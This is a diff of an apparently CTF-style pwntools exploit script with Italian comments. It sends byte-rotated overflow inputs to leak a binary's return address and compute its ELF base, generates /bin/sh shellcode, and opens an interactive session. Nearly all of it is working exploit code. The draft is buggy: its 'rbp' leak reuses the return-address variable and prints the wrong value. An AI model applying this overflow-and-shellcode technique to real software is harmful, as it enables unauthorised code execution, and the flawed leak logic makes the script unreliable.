@@ -41,13 +41,56 @@ continue
 # RWX:        Has RWX segments
 # Stripped:   No
 
-payload = b"\x01" + b"\x00" + b"nadjhf" +b"asdbjk"*200
+
+
+# Posso pre-ruotare i byte
+def pre_rot(data: bytes) -> bytes:
+    return bytes((b-1337) %256 for b in data)
+
+
+# Così mi leakko l'indirizzo di ritorno
+main_addr_leak = b"A"*144 + b"A"*4 + b"A"*8
+
+rbp_addr_leak = b"A"*144 + b"A"*4
+ret_offset = 0x000000000001594
+
+
+payload_prerot_main_addr_leak = pre_rot(main_addr_leak)
+paylaod_preto_rbp_add_leak = pre_rot(rbp_addr_leak)
+
+shellcode = asm(shellcraft.sh())
 
 io = start()
 
 io.sendlineafter(b"> N (1-25): ",b"1337")
 
-io.sendlineafter(b"> Input: ", payload)
+io.sendafter(b"> Input: ", payload_prerot_main_addr_leak)
+
+io.recvuntil(main_addr_leak)
+
+
+
+
+ret_addr = io.recv(6)
+ret_int = u64(ret_addr.ljust(8,b"\x00"))
+
+print(f"Il return si trova a {hex(ret_int)}")
+base = ret_int - ret_offset
+
+print(f"La base dell'ELF si trova a {hex(base)}")
+
+io.recvuntil(b" (y/n) ")
+
+io.sendline(b"y")
+
+io.sendafter(b"> Input: ", paylaod_preto_rbp_add_leak)
+
+io.recvuntil(rbp_addr_leak)
+
+rbp_addr = io.recv(6)
+rbp_addr_int = u64(ret_addr.ljust(8,b"\x00"))
+
+print(f"Il rbp si trova a {hex(ret_int)}")
 
 io.interactive()
 
